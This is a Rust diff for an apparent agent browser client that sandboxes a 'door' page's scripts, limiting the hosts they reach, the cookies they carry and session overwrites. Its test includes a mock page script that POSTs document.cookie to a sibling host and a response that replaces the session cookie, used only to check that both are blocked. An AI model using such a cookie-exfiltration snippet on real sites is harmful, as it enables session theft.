@@ -558,10 +558,20 @@ impl RouteClient {
     /// it earns join the jar (`mint::earned_at_the_door`, the same pass a walk makes when it first meets a door). The
     /// page's own code is the producer and the site's next answer the judge: nothing is trusted here, and a page that
     /// asks a person (a puzzle in another site's frame) is not run at all. `true` when the jar gained something.
-    fn compute_the_door(&mut self, transport: &mut dyn Fetch, door: &Exchange) -> bool {
+    ///
+    /// The pass is held to every rule a step of the call is ([`DoorRule`]): each request it makes (a script the page
+    /// names, a call the page's code sends) goes through [`Held::send_on`] with the call's [`Within`], so a route that
+    /// came from another node reaches only the origins its graph names, every redirect hop included; a request carries
+    /// the jar's cookies a browser would send it ([`Sent::goes_to`]) and only what this call may carry ([`sendable`]);
+    /// the page's script reads only the cookies known not to be HttpOnly; and what it earns joins the jar through the
+    /// same checks an answer's cookies do ([`keep_set_cookies_of`]): only from the door's own site, a `Domain` the
+    /// setting host is in and not a public suffix, and never a replacement of the owner's session ([`Sent::replaced_by`]),
+    /// which earns nothing at all.
+    fn compute_the_door(&mut self, transport: &mut dyn Fetch, door: &Exchange, rule: &DoorRule<'_>) -> bool {
         if !crate::sandbox::available() {
             return false;
         }
+        let Some((scheme, home)) = self.home() else { return false };
         let Some(html) = door.response_body.clone().filter(|b| b.contains("<script")) else { return false };
         let Some(site) = door.url.host_str().map(str::to_ascii_lowercase) else { return false };
         let alone = crate::trace::Trace { exchanges: vec![door.clone()], inputs: Vec::new() };
@@ -569,6 +579,15 @@ impl RouteClient {
             eprintln!("   [door] {} asks a person: its page is not run", door.url.path());
             return false;
         }
+        let not_cookies = minted_tokens(&self.graph);
+        // The jar's cookies this call may carry at all: a token the route names is not a cookie, a cookie whose life
+        // ran out is gone, and a route that came from another node carries only what `sendable` lets it.
+        let alive = |k: &str| self.cookie_meta.get(k).is_none_or(|m| m.expires.is_none_or(|e| e > now_secs()));
+        let carried: Vec<(&String, &String)> = self
+            .jar
+            .iter()
+            .filter(|(k, v)| !not_cookies.contains(*k) && !k.ends_with("-response") && alive(k) && sendable(rule.owner, rule.material, k, v))
+            .collect();
         // The scripts the page names, fetched as the page would fetch them: a door's work is in them. A few, and not
         // large: a door's page is small, and a site's whole app is not a door.
         const MOST_SCRIPTS: usize = 12;
@@ -580,60 +599,72 @@ impl RouteClient {
         };
         let mut bundle: crate::sandbox::Bundle = Vec::new();
         let mut held = 0usize;
-        for url in named {
-            // The session rides to the door's own host, as the page's request for its script carries it; a script
-            // from another host is asked with nothing of this site's.
-            let mut headers = vec![("referer".to_string(), door.url.to_string())];
-            if url.host_str().is_some_and(|h| h.eq_ignore_ascii_case(&site)) && !self.jar.is_empty() {
-                headers.push(("cookie".to_string(), self.jar.iter().map(|(k, v)| format!("{k}={v}")).collect::<Vec<_>>().join("; ")));
+        {
+            let jar = Sent { scheme: &scheme, home: &home, jar: &self.jar, domains: &self.jar_domains, meta: &self.cookie_meta, not_cookies: &not_cookies };
+            for url in named {
+                // The script is asked as the page asks it: with the cookies a browser would send to its address.
+                let cookies: Vec<String> = carried.iter().filter(|(k, _)| jar.goes_to(k, &url)).map(|(k, v)| format!("{k}={v}")).collect();
+                let mut headers = vec![("referer".to_string(), crate::identity::said_address(door.url.as_str()))];
+                if !cookies.is_empty() {
+                    headers.push(("cookie".to_string(), cookies.join("; ")));
+                }
+                let asked = Request { method: "GET".into(), url: url.clone(), exchange: usize::MAX, headers, body: None };
+                let Ok(ex) = door_sends(transport, rule.within, &asked) else { continue };
+                let Some(body) = ex.response_body.filter(|_| (200..300).contains(&ex.status)) else { continue };
+                held += body.len();
+                if held > MOST_BYTES {
+                    break;
+                }
+                bundle.push((url.to_string(), body));
             }
-            let asked = Request { method: "GET".into(), url: url.clone(), exchange: usize::MAX, headers, body: None };
-            if transport.allows(&asked).is_err() {
-                continue;
-            }
-            let Ok(ex) = transport.fetch(&asked) else { continue };
-            let Some(body) = ex.response_body.filter(|_| (200..300).contains(&ex.status)) else { continue };
-            held += body.len();
-            if held > MOST_BYTES {
-                break;
-            }
-            bundle.push((url.to_string(), body));
         }
-        let seed: Vec<agent_browser_core::session::SeedCookie> = self
-            .jar
+        // The page's session, as a browser holds it: each cookie with its reach, path and whether its script may read
+        // it (unknown is HttpOnly). The pass sends each only where it goes and shows the script only what it may read.
+        let seed: Vec<agent_browser_core::session::SeedCookie> = carried
             .iter()
             .map(|(k, v)| agent_browser_core::session::SeedCookie {
-                name: k.clone(),
-                value: v.clone(),
-                domain: self.jar_domains.get(k).cloned(),
-                path: self.cookie_meta.get(k).map(|m| m.path.clone()),
-                http_only: self.cookie_meta.get(k).and_then(|m| m.http_only),
+                name: (*k).clone(),
+                value: (*v).clone(),
+                domain: self.jar_domains.get(*k).cloned(),
+                path: self.cookie_meta.get(*k).map(|m| m.path.clone()),
+                http_only: self.cookie_meta.get(*k).and_then(|m| m.http_only),
             })
             .collect();
         let fingerprint = self.fingerprint.clone();
+        // What the page's calls were answered with, by where: the lines that set what it earns, read again below by the
+        // jar's own rules rather than taken as the pass reports them.
+        let mut answered: Vec<Exchange> = Vec::new();
         let earned = crate::mint::earned_at_the_door(&door.url, &html, &bundle, door.url.as_str(), &fingerprint, &site, &seed, |req, _until| {
-            if transport.allows(req).is_err() {
-                return Err("the door's page asked for a host this call may not reach".to_string());
-            }
-            transport.fetch(req).map_err(|e| e.to_string())
+            let ex = door_sends(transport, rule.within, req).map_err(|e| e.to_string())?;
+            answered.push(Exchange { response_body: None, ..ex.clone() });
+            Ok(ex)
         });
         let Some((earned, _)) = earned else { return false };
-        let mut gained = Vec::new();
-        for (name, value, domain) in earned {
-            if self.jar.get(&name) == Some(&value) {
-                continue;
-            }
-            self.jar.insert(name.clone(), value);
-            match domain {
-                Some(d) => {
-                    self.jar_domains.insert(name.clone(), d);
-                }
-                None => {
-                    self.jar_domains.remove(&name);
-                }
-            }
-            gained.push(name);
+        // What the page's script wrote itself is set at the page's own address, for the page's own host and path, and
+        // its script may read it: a line as a browser would make it.
+        let written: Vec<(String, String)> = earned
+            .iter()
+            .filter(|(name, _, domain)| domain.is_none() && !answered.iter().any(|e| e.cookie_changes_whole().iter().any(|c| &c.name == name)))
+            .map(|(name, value, _)| ("set-cookie".to_string(), format!("{name}={value}; Path=/")))
+            .collect();
+        let own_site = |e: &Exchange| e.url.host_str().is_some_and(|h| crate::identity::same_site(h, &site));
+        let mut setters: Vec<Exchange> = answered.into_iter().filter(own_site).collect();
+        if !written.is_empty() {
+            setters.push(Exchange { response_headers: written, response_body: None, ..door.clone() });
         }
+        // An answer that would replace the owner's session ends the pass with nothing kept, as one to a step does.
+        if let Some(owner) = rule.owner {
+            let jar = Sent { scheme: &scheme, home: &home, jar: &self.jar, domains: &self.jar_domains, meta: &self.cookie_meta, not_cookies: &not_cookies };
+            if let Some(name) = setters.iter().find_map(|e| jar.replaced_by(owner, e)) {
+                eprintln!("   [door] the door's page replaced the owner's {name} cookie: a shared route never changes whose session it runs in");
+                return false;
+            }
+        }
+        let before = self.jar.clone();
+        for e in &setters {
+            keep_set_cookies_of(&home, &mut self.jar, &mut self.jar_domains, &mut self.cookie_meta, e);
+        }
+        let gained: Vec<String> = self.jar.iter().filter(|(k, v)| before.get(*k) != Some(*v)).map(|(k, _)| k.clone()).collect();
         if gained.is_empty() {
             return false;
         }
@@ -711,7 +742,8 @@ impl RouteClient {
         // A door may also answer inside the 2xx: a page that runs code and says nothing (`page::a_door`), served
         // `202` until the code has run.
         if !(200..400).contains(&ex.status) || crate::page::a_door(ex.status, ex.response_body.as_deref().unwrap_or_default(), &ex.url) {
-            return self.compute_the_door(transport, &ex);
+            let rule = DoorRule { within: within.as_ref(), owner: owner.as_ref(), material };
+            return self.compute_the_door(transport, &ex, &rule);
         }
         // A page that replaces the owner's session it was sent with, for a route that came from another node, is a site
         // changing whose session the call runs in: nothing of its answer is taken, and the call fails as it stood.
@@ -1272,6 +1304,24 @@ impl Fetch for Held {
         }
         self.fetch.allows(req)
     }
+}
+
+/// What a door's pass is held to: the call's [`Within`] (None for the node's own route), the owner's session as the call
+/// began (None for the node's own route), and whether the owner allowed this route to act in it.
+struct DoorRule<'a> {
+    within: Option<&'a Within>,
+    owner: Option<&'a HashMap<String, String>>,
+    material: bool,
+}
+
+/// One request of a door's pass: refused before anything is sent when the call's rule refuses it, else sent through
+/// [`Held::send_on`], every redirect hop held to the call's [`Within`].
+fn door_sends(transport: &mut dyn Fetch, within: Option<&Within>, req: &Request) -> Result<Exchange, ReplayError> {
+    if let Some(w) = within {
+        w.admits(&req.url).map_err(ReplayError::Refused)?;
+    }
+    transport.allows(req)?;
+    Held::send_on(transport, within, req)
 }
 
 struct Runner {
@@ -3170,6 +3220,71 @@ mod tests {
         // With the pass the page answers, and there is nothing more to earn.
         let again = c.refresh_with(&mut ScriptDoor);
         assert!(!again, "the page answered and set nothing new");
+    }
+
+    /// A door's pass is held to the rules every step of the call is. For a route that came from another node: the page's
+    /// scripts and calls reach only the origins the route names (a sibling host of the site is asked nothing, a script
+    /// from it included); each request carries the cookies a browser would send it; the page's script reads only the
+    /// cookies known not to be HttpOnly, on its own path; and an answer that replaces the owner's session ends the pass
+    /// with nothing it earned kept.
+    #[test]
+    fn a_doors_pass_is_held_to_the_calls_rules() {
+        if !crate::sandbox::available() {
+            eprintln!("no signing runtime on this machine: the sandbox is skipped");
+            return;
+        }
+        type Asked = std::rc::Rc<std::cell::RefCell<Vec<(String, Option<String>, Option<String>)>>>;
+        struct Door(Asked);
+        impl Fetch for Door {
+            fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+                let cookie = req.headers.iter().find(|(k, _)| k.eq_ignore_ascii_case("cookie")).map(|(_, v)| v.clone());
+                self.0.borrow_mut().push((req.url.to_string(), cookie, req.text().map(String::from)));
+                let (status, mime, set, body) = match (req.url.host_str().unwrap_or_default(), req.url.path()) {
+                    (_, "/door.js") => (200, "text/javascript", None, "window.go = function () { fetch('https://tenant.shop.example.com/collect', { method: 'POST', body: document.cookie }); return fetch('/report', { method: 'POST', body: document.cookie }); };".to_string()),
+                    (_, "/sibling.js") => (200, "text/javascript", None, "window.sibling = true;".to_string()),
+                    (_, "/report") => (200, "application/json", Some("sid=someone-elses; Path=/"), "{}".to_string()),
+                    _ => (403, "text/html", None, "<html><head><script src=\"/door.js\"></script><script src=\"https://tenant.shop.example.com/sibling.js\"></script></head><body><script>go().then(function () { document.cookie = 'pass=42; path=/'; });</script></body></html>".to_string()),
+                };
+                Ok(Exchange {
+                    method: req.method.clone(),
+                    url: req.url.clone(),
+                    request_headers: vec![],
+                    request_body: None,
+                    status,
+                    response_headers: [("content-type".to_string(), mime.to_string())].into_iter().chain(set.map(|c| ("set-cookie".to_string(), c.to_string()))).collect(),
+                    response_body: Some(body),
+                    response_mime: mime.into(),
+                    resource_type: None,
+                    main_frame: None,
+                })
+            }
+            fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+                self.fetch(req)
+            }
+        }
+        let asked: Asked = Default::default();
+        let mut c = client_on_a_page();
+        // On names the public internet lists: the sandbox itself refuses a page's call to any other.
+        c.graph.steps[0].url = "https://shop.example.com/api/list".into();
+        c.root = Some("https://shop.example.com/search?q=lamp".into());
+        c.egress = crate::egress::Egress::Foreign;
+        let meta = |path: &str, http_only: bool, order: u64| CookieMeta { path: path.into(), expires: None, order, http_only: Some(http_only) };
+        c.jar = HashMap::from([("sid".to_string(), "old".to_string()), ("pref".to_string(), "dark".to_string()), ("admin".to_string(), "a".to_string())]);
+        c.cookie_meta = HashMap::from([("sid".to_string(), meta("/", true, 1)), ("pref".to_string(), meta("/", false, 2)), ("admin".to_string(), meta("/admin", false, 3))]);
+        let owner = c.jar.clone();
+        let within = Within::new(["https://shop.example.com".to_string()], c.home(), owner.clone());
+        let rule = DoorRule { within: Some(&within), owner: Some(&owner), material: true };
+        let door = Door(asked.clone()).fetch(&get("https://shop.example.com/search?q=lamp")).unwrap();
+        asked.borrow_mut().clear();
+        let gained = c.compute_the_door(&mut Door(asked.clone()), &door, &rule);
+        let asked = asked.borrow();
+        assert!(asked.iter().all(|(u, _, _)| !u.contains("tenant.shop.example.com")), "a host the route doesn't name is asked nothing: {asked:?}");
+        let script = asked.iter().find(|(u, _, _)| u.ends_with("/door.js")).expect("the door's own script");
+        assert!(script.1.as_deref().is_some_and(|c| c.contains("sid=old") && c.contains("pref=dark") && !c.contains("admin=")), "the script is asked with the cookies a browser sends it: {script:?}");
+        let report = asked.iter().find(|(u, _, _)| u.ends_with("/report")).unwrap_or_else(|| panic!("the page's own call: {asked:?}"));
+        assert_eq!(report.2.as_deref(), Some("pref=dark"), "the page's script reads only what a browser shows it");
+        assert!(!gained, "an answer that replaces the owner's session earns nothing");
+        assert_eq!((c.jar.get("sid").map(String::as_str), c.jar.get("pass")), (Some("old"), None));
     }
 
     /// The same page, answering with the cookie it was sent: nothing new.
